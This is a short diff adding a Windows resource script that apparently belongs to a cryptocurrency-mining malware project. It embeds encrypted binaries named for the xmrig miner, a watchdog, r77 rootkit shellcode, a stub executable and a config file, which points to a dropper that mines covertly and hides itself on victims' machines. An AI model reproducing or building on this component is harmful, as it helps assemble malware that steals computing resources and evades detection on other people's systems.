@@ -1,0 +1,8 @@
+#include "resource.h"
+
+IDR_MINER            RCDATA "encrypted\\xmrig.bin"
+IDR_WATCHDOG         RCDATA "encrypted\\watchdog.bin"
+IDR_R77_SHELLCODE    RCDATA "encrypted\\r77_shellcode.bin"
+IDR_MINER_WATCHDOG   RCDATA "encrypted\\xmrig.bin"
+IDR_STUB_EXE         RCDATA "encrypted\\stub32.bin"
+IDR_CONFIG           RCDATA "encrypted\\config.bin"
